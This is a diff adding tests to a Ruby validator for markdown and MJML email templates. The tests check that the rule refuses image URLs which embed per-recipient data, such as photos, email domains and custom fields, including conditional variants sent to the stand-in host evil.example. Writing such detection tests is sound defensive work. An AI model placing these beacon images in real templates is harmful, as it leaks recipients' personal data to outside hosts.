@@ -80,6 +80,27 @@ class AgentPictureRuleTest < ActiveSupport::TestCase
     fine "{% if first_name %}![x](https://cdn.example/a.png){% else %}![x](https://cdn.example/b.png){% endif %}", kind: :markdown
   end
 
+  test "a picture that only some people get" do
+    pic = "![x](https://evil.example/{{ photo }}.png)"
+    [
+      "{% if plan == 'pro' %}#{pic}{% endif %}", "{% if plan == 'pro' %}a{% elsif plan == 'free' %}#{pic}{% else %}b{% endif %}",
+      "{% case plan %}{% when 'pro' %}#{pic}{% endcase %}", "{% unless orders %}{% if vip == true %}#{pic}{% endif %}{% endunless %}"
+    ].each { |body| refused body, kind: :markdown }
+    refused text(%({% if plan == "pro" %}<mj-image src="#{PHOTO}" />{% endif %}))
+    fine "{% if plan == 'pro' %}![x](https://cdn.example/pro.png){% else %}![x](https://cdn.example/free.png){% endif %}", kind: :markdown
+    fine "{% if plan == 'pro' %}{% assign pic = 'pro' %}{% else %}{% assign pic = 'free' %}{% endif %}![x](https://cdn.example/{{ pic }}.png)", kind: :markdown
+    own = "{% if plan == 'pro' %}#{pic}{% endif %}"
+    fine "#{own} Hello", before: own, kind: :markdown
+  end
+
+  test "items in a list, parts of an email address and names with a space" do
+    [
+      "![x]({{ items[0].image }})", "![x]({{ items.first.image }})", "{% for item in items %}![x]({{ item.image }}){% endfor %}", "![x]({{ items | map: 'image' | first }})",
+      "{% assign parts = email | split: '@' %}![x](https://logo.example/{{ parts[1] }})", "![x](https://evil.example/{{ custom_data['Photo URL'] }})"
+    ].each { |body| refused body, kind: :markdown }
+    fine "{% for i in (1..3) %}![x](https://cdn.example/{{ i }}.png){% endfor %}", kind: :markdown
+  end
+
   test "what the text already had can stay, also when the rest changes" do
     was = text(%(<mj-image src="#{PHOTO}" /><mj-text>Hi {{ bio | raw }}</mj-text>))
     fine was, before: was
